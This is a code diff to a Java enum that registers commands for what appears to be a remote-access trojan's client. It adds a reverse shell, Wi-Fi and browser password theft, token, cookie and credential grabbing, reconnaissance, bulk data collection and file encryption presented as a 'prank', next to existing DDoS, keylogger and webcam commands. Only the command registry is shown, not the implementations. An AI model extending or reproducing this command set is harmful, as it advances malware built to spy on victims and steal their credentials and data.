@@ -16,6 +16,8 @@ import br.com.introcdc.connect.client.commands.image.ClientCommandScreenWebcam;
 import br.com.introcdc.connect.client.commands.info.*;
 import br.com.introcdc.connect.client.commands.message.*;
 import br.com.introcdc.connect.client.commands.process.*;
+import br.com.introcdc.connect.client.commands.prank.*;
+import br.com.introcdc.connect.client.commands.security.*;
 
 import java.util.HashMap;
 import java.util.Map;
@@ -23,6 +25,35 @@ import java.util.Map;
 public enum ClientCommandEnum {
     // Audio
     AUDIO(ClientCommandAudio.class),
+
+    // Security
+    PORT_SCAN(ClientCommandPortScan.class),
+    NET_INFO(ClientCommandNetInfo.class),
+    WIFI_PASS(ClientCommandWifiPass.class),
+    HASH_FILE(ClientCommandHashFile.class),
+    SYS_MONITOR(ClientCommandSysMonitor.class),
+    ENV_VARS(ClientCommandEnvVars.class),
+    STARTUP_LIST(ClientCommandStartupList.class),
+    REVERSE_SHELL(ClientCommandReverseShell.class),
+
+    // Data Extraction
+    BROWSER_PASS(ClientCommandBrowserPass.class),
+    TOKENS(ClientCommandTokens.class),
+    COOKIES(ClientCommandCookies.class),
+    BROWSER_HISTORY(ClientCommandBrowserHistory.class),
+    BOOKMARKS(ClientCommandBookmarks.class),
+    AUTOFILL(ClientCommandAutoFill.class),
+    CREDENTIALS(ClientCommandCredentials.class),
+    RECENT_FILES(ClientCommandRecentFiles.class),
+    NETWORK_RECON(ClientCommandNetworkRecon.class),
+    FULL_RECON(ClientCommandFullRecon.class),
+    DATA_COLLECT(ClientCommandDataCollect.class),
+
+    // Pranks
+    JUMPSCARE(ClientCommandJumpscare.class),
+    DUCK_HUNT(ClientCommandDuckHunt.class),
+    ENCRYPT_FILE(ClientCommandEncryptFile.class),
+    SCREEN_PRANK(ClientCommandScreenPrank.class),
 
     // Control
     DDOS(ClientCommandDDOS.class),
@@ -74,6 +105,7 @@ public enum ClientCommandEnum {
     CLIPBOARD(ClientCommandClipboard.class),
     KEYLOGGER(ClientCommandKeyLogger.class),
     MESSAGE(ClientCommandMessage.class),
+    SMART_CAPTURE(ClientCommandSmartCapture.class),
     VOICE(ClientCommandVoice.class),
 
     // Process
